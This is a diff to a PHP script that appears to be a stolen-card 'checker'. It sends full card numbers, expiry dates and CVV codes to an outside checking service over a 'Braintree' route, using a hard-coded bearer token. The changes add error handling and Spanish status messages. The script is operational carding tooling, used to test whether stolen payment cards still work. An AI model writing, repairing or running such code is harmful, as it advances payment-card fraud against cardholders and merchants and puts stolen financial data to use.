@@ -115,22 +115,26 @@
     $headers = array();
     $headers[] = 'GFR-Bearer: 28CB120F-0f5D-9Bbc-3dcE-74ae59c1AB41';
 
-    $json = $curl::Post('https://gfr.4p15f0rchk.work/PremiumService/',$data = 'type=Check&Card='.$cc.'|'.$mes.'|'.$ano.'|'.$cvv.'&Route=Braintree_0_5', $headers)->body;
+    $curlResponse = $curl::Post('https://gfr.4p15f0rchk.work/PremiumService/',$data = 'type=Check&Card='.$cc.'|'.$mes.'|'.$ano.'|'.$cvv.'&Route=Braintree_0_5', $headers);
+    $json = isset($curlResponse->body) ? $curlResponse->body : '';
 
-    $data = json_decode($json, true);
+    $data = null;
+    if (!empty($json)) {
+        $data = json_decode($json, true);
+    }
     
     if (!is_array($data) || !isset($data["result"])) {
-        $data = ["result" => ["response" => "", "status" => ""]];
+        $data = ["result" => ["response" => "Gateway timeout - Intenta nuevamente", "status" => "Error"]];
     }
 
     $response = $data["result"]["response"] ?? '';
     $status = $data["result"]["status"] ?? '';
     
     if (empty($response)) {
-        $response = "Error: No response from gateway";
+        $response = "Gateway no disponible - Intenta mas tarde";
     }
     if (empty($status)) {
-        $status = "Unknown";
+        $status = "Error";
     }
 
 
